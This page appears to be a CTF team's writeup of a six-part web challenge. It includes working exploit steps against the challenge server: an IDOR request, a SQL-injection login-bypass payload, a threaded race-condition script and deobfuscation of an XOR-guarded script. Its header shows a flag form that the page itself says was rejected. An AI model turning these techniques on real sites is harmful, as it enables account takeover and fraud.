@@ -1,0 +1,357 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Back2Basics · h4ckc0n 2026 writeup · NXT_CTFS</title>
+<meta name="description" content="Six foundational web bugs - robots.txt, IDOR, a JWT claim, SQLi, a TOCTOU race and an XOR-obfuscated polyfill - each leak one fragment of the flag." />
+<link rel="icon" href="../images/brand/logo-v2.png" type="image/png" />
+<link rel="stylesheet" href="../css/fonts.css?v=80d02232" />
+<link rel="stylesheet" href="../css/base.css?v=158fffd0" />
+<link rel="stylesheet" href="../css/components.css?v=2f973cf7" />
+<link rel="stylesheet" href="../css/pages.css?v=15906e9c" />
+<script>document.documentElement.classList.add('js');</script>
+</head>
+<body>
+
+<nav class="nav" id="nav">
+  <div class="container nav-inner">
+    <div class="nav-id">
+      <a href="../index.html#top" class="brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span class="brand-name">NXT_CTFS</span>
+      </a>
+    </div>
+    <div class="nav-links">
+      <a href="../writeups.html" class="is-active">writeups</a>
+      <a href="../index.html#team">team</a>
+      <a href="../index.html#shell">try a box</a>
+      <a href="../index.html#join">join</a>
+    </div>
+    <div class="nav-cta">
+      <a href="../index.html#join" class="btn btn-secondary">Join us</a>
+      <button class="nav-toggle" id="navToggle" aria-label="Toggle menu" aria-expanded="false">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <line x1="4" y1="7" x2="20" y2="7"></line>
+          <line x1="4" y1="12" x2="20" y2="12"></line>
+          <line x1="4" y1="17" x2="20" y2="17"></line>
+        </svg>
+      </button>
+    </div>
+  </div>
+  <div class="mobile-panel" id="mobilePanel">
+    <a href="../writeups.html">writeups</a>
+    <a href="../index.html#team">team</a>
+    <a href="../index.html#shell">try a box</a>
+    <a href="../index.html#join">join</a>
+  </div>
+</nav>
+
+<div class="wu-progress" aria-hidden="true"><div class="wu-progress-bar" id="wuProgress"></div></div>
+  <main class="page-main container" id="top">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../index.html#top">nxt_ctfs</a> <span aria-hidden="true">/</span> <a href="../writeups.html">writeups</a> <span aria-hidden="true">/</span> <a href="../events/h4ckc0n-2026.html">h4ckc0n-2026</a> <span aria-hidden="true">/</span> <span>back2basics</span></nav>
+
+  <header class="page-head">
+    
+    <div class="page-head-body">
+      <h1>Back2Basics <span class="page-sub">six web primitives in a row</span></h1>
+      <div class="page-meta"><span class="wu-cat wu-cat-web">web</span></div>
+      
+      <div class="wu-flagrow">
+        <span class="wu-flagrow-k">flag</span>
+        <code id="wuFlag">d4rk{r0b0t_1D0R_J//T_5Q1_T0(T0U_P0LYF1LL}</code>
+        <button type="button" class="wu-copy" data-copy="#wuFlag" aria-label="Copy flag">copy</button>
+      </div>
+    </div>
+  </header>
+
+    <div class="wu-layout">
+    <article class="wu-article">
+<blockquote>
+<p><code>d4rk{r0b0t_1D0R_J//T_5Q1_T0(T0U_P0LYF1LL}</code></p>
+</blockquote>
+<h2 id="summary"><a class="wu-anchor" href="#summary" aria-hidden="true">#</a>Summary</h2>
+<p><code>https://web-basics-chall.onrender.com/</code> (&quot;The old road&quot;, a small product-store app) is
+an anthology of six classic web primitives. Each primitive, when pulled off, makes the
+server print one <code>[n/6] &lt;VALUE&gt;</code> label, and the six labels concatenated give the flag
+(<code>flag format: d4rk{frag1_frag2_frag3_frag4_frag5_frag6}</code>). The six are, in order:</p>
+<ol>
+<li><strong>r0b0t</strong> — a <code>robots.txt</code> <code>Disallow</code> pointing at an unlinked staff notes page.</li>
+<li><strong>1D0R</strong> — <code>GET /api/users/1</code> returns the admin&#39;s record to any authenticated member.</li>
+<li><strong>J//T</strong> — every issued JWT carries a hidden <code>note</code> claim containing the fragment
+(with literal backslashes, a stylised &quot;W&quot; — see the pitfalls).</li>
+<li><strong>5Q1</strong> — a SQL-injection auth bypass on <code>POST /api/staff-login</code>.</li>
+<li><strong>T0(T0U</strong> — a one-coupon-per-user <code>POST /api/redeem</code> has a check-then-act race, so
+~40 concurrent redeems over-credit the balance past the vault threshold.</li>
+<li><strong>P0LYF1LL</strong> — <code>/static/polyfill.min.js</code> hides a guarded XOR &quot;lantern&quot; that only
+decrypts when a magic query parameter is present.</li>
+</ol>
+<p>Nothing here is exotic; the challenge is deliberately &quot;back to basics&quot;, and the only
+real trap is fragment 3&#39;s escaping.</p>
+<h2 id="solution-exploit"><a class="wu-anchor" href="#solution-exploit" aria-hidden="true">#</a>Solution / Exploit</h2>
+<p>Target base URL used throughout: <code>B=https://web-basics-chall.onrender.com</code>.</p>
+<h3 id="1-16-robotstxt-internal-notes"><a class="wu-anchor" href="#1-16-robotstxt-internal-notes" aria-hidden="true">#</a>1. [1/6] robots.txt -&gt; /internal-notes/</h3>
+<figure class="wu-code" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">$ curl -s <span class="hljs-variable">$B</span>/robots.txt</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">User-agent: *</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">Disallow: /internal-notes/</span></span></code></pre>
+      
+    </figure><p><code>/internal-notes/</code> is a staff-only page that prints the first label plus three hints for
+the rest of the chain (the <code>api</code> gatekeeper, the &quot;boarded shut&quot; old ledger window, and
+the &quot;borrowed tongue hides a lantern ... whispered name and a whispered word&quot;):</p>
+<figure class="wu-code wu-code-output" data-lines="5">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-text">$ curl -s $B/internal-notes/
+...
+&lt;p&gt;&lt;strong&gt;[1/6] r0b0t&lt;/strong&gt;&lt;/p&gt;
+&lt;ul&gt;&lt;li&gt;Every soul of this house keeps a scroll at the gate named api, shelved by number.
+The gatekeeper counts the numbers, not the faces.&lt;/li&gt; ...</code></pre>
+      
+    </figure><p>Fragment 1: <code>r0b0t</code>.</p>
+<h3 id="2-26-idor-on-apiusers1"><a class="wu-anchor" href="#2-26-idor-on-apiusers1" aria-hidden="true">#</a>2. [2/6] IDOR on /api/users/1</h3>
+<p>The client app (<code>/static/app.js</code>) shows the API surface — register/login store a
+<code>session_token</code> in <code>localStorage</code> and send it as <code>Authorization: Bearer ...</code>:</p>
+<figure class="wu-code" data-lines="6">
+      <figcaption>
+        
+        <span class="wu-code-lang">js</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-js"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">async</span> <span class="hljs-keyword">function</span> <span class="hljs-title function_">sendRequest</span>(<span class="hljs-params">path, { method = <span class="hljs-string">&quot;GET&quot;</span>, payload } = {}</span>) {</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">  <span class="hljs-keyword">const</span> headers = {};</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">  <span class="hljs-keyword">const</span> token = <span class="hljs-variable language_">localStorage</span>.<span class="hljs-title function_">getItem</span>(tokenStorageKey);</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">  <span class="hljs-keyword">if</span> (token) headers.<span class="hljs-property">Authorization</span> = <span class="hljs-string">`Bearer <span class="hljs-subst">${token}</span>`</span>;</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">  ...</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">}</span></span></code></pre>
+      
+    </figure><p>Registering a throwaway member and asking for user <code>1</code> returns the admin&#39;s record
+(the &quot;gatekeeper counts the numbers, not the faces&quot;):</p>
+<figure class="wu-code" data-lines="7">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">$ curl -s -XPOST <span class="hljs-variable">$B</span>/api/register -H <span class="hljs-string">&#x27;Content-Type: application/json&#x27;</span> \</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">    -d <span class="hljs-string">&#x27;{&quot;username&quot;:&quot;b2b1794694313&quot;,&quot;password&quot;:&quot;pw123456&quot;}&#x27;</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">{<span class="hljs-string">&quot;token&quot;</span>:<span class="hljs-string">&quot;eyJhbG...11p4&quot;</span>,<span class="hljs-string">&quot;user&quot;</span>:{<span class="hljs-string">&quot;id&quot;</span>:2921,<span class="hljs-string">&quot;username&quot;</span>:<span class="hljs-string">&quot;b2b1794694313&quot;</span>}}</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">$ curl -s <span class="hljs-variable">$B</span>/api/users/1 -H <span class="hljs-string">&quot;Authorization: Bearer <span class="hljs-variable">$TOK</span>&quot;</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">{<span class="hljs-string">&quot;id&quot;</span>:1,<span class="hljs-string">&quot;username&quot;</span>:<span class="hljs-string">&quot;admin&quot;</span>,<span class="hljs-string">&quot;bio&quot;</span>:<span class="hljs-string">&quot;[2/6] 1D0R. The seal each member carries hath</span></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc"><span class="hljs-string">writing in its middle, for those who dare to look.&quot;</span>}</span></span></code></pre>
+      
+    </figure><p>Fragment 2: <code>1D0R</code> (and the bio is the hint for fragment 3: the token&#39;s middle).</p>
+<h3 id="3-36-the-hidden-jwt-claim"><a class="wu-anchor" href="#3-36-the-hidden-jwt-claim" aria-hidden="true">#</a>3. [3/6] the hidden JWT claim</h3>
+<p>Base64-decoding the payload of any freshly issued token reveals a <code>note</code> claim that
+carries the third fragment:</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-text">{&quot;sub&quot;:&quot;2900&quot;,&quot;username&quot;:&quot;b2b_1794693536&quot;,&quot;role&quot;:&quot;member&quot;,&quot;note&quot;:&quot;[3/6] J\/\/T&quot;,
+ &quot;iat&quot;:1794693536,&quot;exp&quot;:1794736736}</code></pre>
+      
+    </figure><p>Fragment 3 as the server records it: <code>J\/\/T</code> — that is <code>J</code>, then one literal
+backslash, <code>/</code>, one literal backslash, <code>/</code>, <code>T</code>. The <code>\/\/</code> is a stylised <code>W</code>, so
+the fragment spells <code>JWT</code>, but the backslashes are part of the value. The naive reading
+<code>J//T</code> is rejected by the flag checker.</p>
+<h3 id="4-46-sqli-auth-bypass-on-apistaff-login"><a class="wu-anchor" href="#4-46-sqli-auth-bypass-on-apistaff-login" aria-hidden="true">#</a>4. [4/6] SQLi auth bypass on /api/staff-login</h3>
+<p>The staff-login page&#39;s prose is the hint — &quot;Speak thy foe&#39;s true name, then silence all
+that follows it. The house forgets whatever comes after the forgetting-mark.&quot; — i.e. an
+unparameterised query where <code>--</code> comments out the password check:</p>
+<figure class="wu-code" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">$ curl -s -XPOST <span class="hljs-variable">$B</span>/api/staff-login -H <span class="hljs-string">&#x27;Content-Type: application/json&#x27;</span> \</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">    -d <span class="hljs-string">&#x27;{&quot;username&quot;:&quot;admin&#x27;</span><span class="hljs-string">&quot;&#x27;&quot;</span><span class="hljs-string">&#x27;--&quot;,&quot;password&quot;:&quot;x&quot;}&#x27;</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">{<span class="hljs-string">&quot;message&quot;</span>:<span class="hljs-string">&quot;Welcome back, admin.&quot;</span>,<span class="hljs-string">&quot;secret&quot;</span>:<span class="hljs-string">&quot;[4/6] 5Q1&quot;</span>}</span></span></code></pre>
+      
+    </figure><p>Fragment 4: <code>5Q1</code>.</p>
+<h3 id="5-56-toctou-race-on-apiredeem-apivault"><a class="wu-anchor" href="#5-56-toctou-race-on-apiredeem-apivault" aria-hidden="true">#</a>5. [5/6] TOCTOU race on /api/redeem -&gt; /api/vault</h3>
+<p>The dashboard exposes a per-user coupon redeem and a vault endpoint. The redeem is a
+classic check-then-act: it reads the balance, checks eligibility, then credits — with no
+locking. Firing 40 concurrent redeems of <code>WELCOME100</code> credits the account many times
+over. From <code>back2basics_artifacts/back2basics_race.py</code>:</p>
+<figure class="wu-code" data-lines="14">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-7" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-7"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">worker</span>():</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">    s, b = req(<span class="hljs-string">&quot;/api/redeem&quot;</span>, <span class="hljs-string">&quot;POST&quot;</span>, tok, {<span class="hljs-string">&quot;code&quot;</span>: <span class="hljs-string">&quot;WELCOME100&quot;</span>})</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">    <span class="hljs-keyword">with</span> lock: results.append((s, b))</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">ths = [threading.Thread(target=worker) <span class="hljs-keyword">for</span> _ <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">40</span>)]</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc"><span class="hljs-keyword">for</span> t <span class="hljs-keyword">in</span> ths: t.start()</span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc"><span class="hljs-keyword">for</span> t <span class="hljs-keyword">in</span> ths: t.join()</span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc">ok = <span class="hljs-built_in">sum</span>(<span class="hljs-number">1</span> <span class="hljs-keyword">for</span> s, _ <span class="hljs-keyword">in</span> results <span class="hljs-keyword">if</span> s == <span class="hljs-number">200</span>)</span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc"><span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;redeem 200s:&quot;</span>, ok, <span class="hljs-string">&quot;of&quot;</span>, <span class="hljs-built_in">len</span>(results))</span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc"><span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;sample:&quot;</span>, results[:<span class="hljs-number">3</span>])</span></span>
+<span class="wu-line" data-line="12"><span class="wu-ln">12</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="13"><span class="wu-ln">13</span><span class="wu-lc"><span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;ME:&quot;</span>, req(<span class="hljs-string">&quot;/api/me&quot;</span>, token=tok)[<span class="hljs-number">1</span>])</span></span>
+<span class="wu-line" data-line="14"><span class="wu-ln">14</span><span class="wu-lc"><span class="hljs-built_in">print</span>(<span class="hljs-string">&quot;VAULT:&quot;</span>, req(<span class="hljs-string">&quot;/api/vault&quot;</span>, token=tok)[<span class="hljs-number">1</span>])</span></span></code></pre>
+      
+    </figure><p>Recorded run:</p>
+<figure class="wu-code wu-code-output" data-lines="7">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-8" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-8"><code class="language-text">user: rc_1794693577 id: 2904
+redeem 200s: 38 of 40
+sample: [(200, '{&quot;message&quot;:&quot;Coupon redeemed.&quot;,&quot;balance&quot;:100}'),
+         (200, '{&quot;message&quot;:&quot;Coupon redeemed.&quot;,&quot;balance&quot;:200}'),
+         (200, '{&quot;message&quot;:&quot;Coupon redeemed.&quot;,&quot;balance&quot;:300}')]
+ME: {&quot;id&quot;:2904,&quot;username&quot;:&quot;rc_1794693577&quot;,&quot;bio&quot;:&quot;New member.&quot;,&quot;balance&quot;:3800}
+VAULT: {&quot;fragment&quot;:&quot;[5/6] T0(T0U&quot;}</code></pre>
+      
+    </figure><p>Fragment 5: <code>T0(T0U</code>.</p>
+<h3 id="6-66-the-obfuscated-polyfill-lantern"><a class="wu-anchor" href="#6-66-the-obfuscated-polyfill-lantern" aria-hidden="true">#</a>6. [6/6] the obfuscated polyfill &quot;lantern&quot;</h3>
+<p>Every page loads <code>/static/polyfill.min.js</code>, an 18 KB javascript-obfuscator blob with a
+base64 string table. Its final IIFE is a <em>guarded XOR lantern</em>: it reads a query
+parameter, returns unless that parameter matches a secret, and otherwise XOR-decrypts a
+base64 blob and writes the plaintext to <code>#polyfill-debug</code> (a <code>&lt;div&gt;</code> present in every
+page footer). Deobfuscating the string table and the tail of the IIFE gives:</p>
+<figure class="wu-code" data-lines="12">
+      <figcaption>
+        
+        <span class="wu-code-lang">js</span>
+        <button type="button" class="wu-copy" data-copy="#code-9" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-9"><code class="language-js"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">var</span> param   = <span class="hljs-string">&#x27;shimdebug&#x27;</span>;                      <span class="hljs-comment">// ?shimdebug=&lt;secret&gt;</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">    secret  = &lt;string-table entry&gt;;             // w3bCh41n</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">    key     = &lt;string-table entry&gt;;             // w3bCh41n</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">    blob    = &lt;string-table entry&gt;;             // LAVNdTUUYV47aiRyJHg=</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">    params  = new URLSearchParams(window.location.search);</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">if (params.get(param) !== secret) return;       // guard</span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">var raw = atob(blob), out = &#x27;&#x27;;</span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc">for (var i = 0; i &lt; raw.length; i++)</span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc">    out += String.fromCharCode(raw.charCodeAt(i) ^ key.charCodeAt(i % key.length));</span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc">console.log(out);</span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc">var el = document.getElementById(&#x27;polyfill-debug&#x27;);</span></span>
+<span class="wu-line" data-line="12"><span class="wu-ln">12</span><span class="wu-lc">el &amp;&amp; (el.textContent = out);</span></span></code></pre>
+      
+    </figure><p>The string table (captured by the decode harness
+<code>back2basics_artifacts/back2basics_deobf.js</code>, which wraps <code>decodeURIComponent</code> and dumps
+every argument) yields the three strings <code>shimdebug</code>, <code>w3bCh41n</code>, <code>polyfill-debug</code>
+adjacent to each other, confirming the guard, the key and the sink. Decoding is a
+straight XOR:</p>
+<figure class="wu-code" data-lines="5">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-10" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-10"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-meta">&gt;&gt;&gt; </span><span class="hljs-keyword">import</span> base64</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-meta">&gt;&gt;&gt; </span>blob = base64.b64decode(<span class="hljs-string">&quot;LAVNdTUUYV47aiRyJHg=&quot;</span>)</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-meta">&gt;&gt;&gt; </span>key  = <span class="hljs-string">b&quot;w3bCh41n&quot;</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"><span class="hljs-meta">&gt;&gt;&gt; </span><span class="hljs-built_in">bytes</span>(b ^ key[i % <span class="hljs-built_in">len</span>(key)] <span class="hljs-keyword">for</span> i, b <span class="hljs-keyword">in</span> <span class="hljs-built_in">enumerate</span>(blob))</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc"><span class="hljs-string">b&#x27;[6/6] P0LYF1LL&#x27;</span></span></span></code></pre>
+      
+    </figure><p>Fragment 6: <code>P0LYF1LL</code>. (The lead also confirmed this live in the browser by
+neutralising the guard <code>return</code> so the real lantern executed.)</p>
+<h3 id="7-assemble"><a class="wu-anchor" href="#7-assemble" aria-hidden="true">#</a>7. Assemble</h3>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-11" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-11"><code class="language-text">r0b0t + 1D0R + J\/\/T + 5Q1 + T0(T0U + P0LYF1LL</code></pre>
+      
+    </figure><h2 id="flags"><a class="wu-anchor" href="#flags" aria-hidden="true">#</a>Flag(s)</h2>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-12" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-12"><code class="language-text">d4rk{r0b0t_1D0R_J\/\/T_5Q1_T0(T0U_P0LYF1LL}</code></pre>
+      
+    </figure><p>(The <code>\/\/</code> above is one literal backslash before each slash — the stylised
+&quot;W&quot; the source <code>RESULT-back2basics.md</code> describes, and exactly what the JWT payload
+claim carries: <code>J \ / \ / T</code>.)</p>
+<h3 id="alternates"><a class="wu-anchor" href="#alternates" aria-hidden="true">#</a>Alternates</h3>
+<ul>
+<li><code>d4rk{r0b0t_1D0R_J//T_5Q1_T0(T0U_P0LYF1LL}</code> — the &quot;readable&quot; form recorded in the
+artifact <code>back2basics_EVIDENCE.txt</code> under <code>## ASSEMBLED</code>, and the form in the
+README cross-check table. <code>RESULT-back2basics.md</code> records this as <strong>rejected</strong>: the
+third fragment must keep its backslashes.</li>
+</ul>
+<h2 id="notes-pitfalls"><a class="wu-anchor" href="#notes-pitfalls" aria-hidden="true">#</a>Notes / Pitfalls</h2>
+<ul>
+<li><strong>Fragment 3 is the whole difficulty.</strong> <code>RESULT-back2basics.md</code> records an earlier
+agent flag using <code>J//T</code> that was rejected, and states explicitly: &quot;the value contains
+literal BACKSLASHES: J \ / \ / T (the <code>\/\/</code> renders as a stylised &#39;W&#39; =&gt; &#39;JWT&#39;).
+The common reading <code>J//T</code> is WRONG and gets rejected.&quot; Copy the backslashes.</li>
+<li><strong>Fragment 6 had a fabricated XOR earlier.</strong> The shipped summary claimed
+&quot;base64 blob ^ key <code>w3bCh41n</code>&quot; produced the fragment, but <code>RESULT-back2basics.md</code>
+records that as a <em>fabricated</em> XOR; the real value was only accepted after the actual
+lantern was executed (by neutralising the guard <code>return</code> and reading the
+<code>#polyfill-debug</code> output). The XOR above is the one the real lantern performs.</li>
+<li><strong>The lantern is inert by default.</strong> With no <code>?shimdebug=</code> parameter the IIFE returns
+immediately, which is why the page looks clean and why a naive <code>curl</code> of the file
+shows only obfuscated noise.</li>
+<li><strong>The staff-login hint is prose.</strong> &quot;The house forgets whatever comes after the
+forgetting-mark&quot; is the <code>--</code> comment; there is no clever parser to defeat.</li>
+<li><strong>The race is a race, not an arithmetic bug.</strong> The 200s are inconsistent (38 of 40 in
+the recorded run) — that is the signature of check-then-act, not of a repeatable
+double-credit.</li>
+</ul>
+
+    </article>
+    <nav class="wu-toc" aria-label="On this page">
+        <button type="button" class="wu-toc-toggle" aria-expanded="false">On this page</button>
+        <p class="wu-toc-h">On this page</p>
+        <ol><li><a href="#summary">Summary</a></li><li><a href="#solution-exploit">Solution / Exploit</a><ol class="wu-toc-sub"><li><a href="#1-16-robotstxt-internal-notes">1. [1/6] robots.txt -&gt; /internal-notes/</a></li><li><a href="#2-26-idor-on-apiusers1">2. [2/6] IDOR on /api/users/1</a></li><li><a href="#3-36-the-hidden-jwt-claim">3. [3/6] the hidden JWT claim</a></li><li><a href="#4-46-sqli-auth-bypass-on-apistaff-login">4. [4/6] SQLi auth bypass on /api/staff-login</a></li><li><a href="#5-56-toctou-race-on-apiredeem-apivault">5. [5/6] TOCTOU race on /api/redeem -&gt; /api/vault</a></li><li><a href="#6-66-the-obfuscated-polyfill-lantern">6. [6/6] the obfuscated polyfill &quot;lantern&quot;</a></li><li><a href="#7-assemble">7. Assemble</a></li></ol></li><li><a href="#flags">Flag(s)</a><ol class="wu-toc-sub"><li><a href="#alternates">Alternates</a></li></ol></li><li><a href="#notes-pitfalls">Notes / Pitfalls</a></li></ol>
+      </nav>
+  </div>
+
+  <nav class="wu-pager" aria-label="More writeups">
+    <a class="wu-pager-link wu-pager-prev wu-pager-index" href="../events/h4ckc0n-2026.html"><span class="wu-pager-dir">Competition</span><span class="wu-pager-name">h4ckc0n 2026</span></a>
+    <a class="wu-pager-link wu-pager-next" href="bandswidth.html"><span class="wu-pager-dir">Next &rarr;</span><span class="wu-pager-name">bandswidth</span></a>
+  </nav>
+</main>
+
+<footer class="footer container">
+  <div class="footer-grid">
+    <div>
+      <a href="../index.html#top" class="footer-brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span>NXT_CTFS</span>
+      </a>
+      <p class="footer-tag">A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="footer-col">
+      <h4>Connect</h4>
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+  </div>
+  <div class="footer-bottom">
+    <span>&copy; 2026 NXT_CTFS. All rights reserved.</span>
+    <span class="footer-hint">Two flags on this page. One is in the sandbox.</span>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=f4895203"></script>
+</body>
+</html>
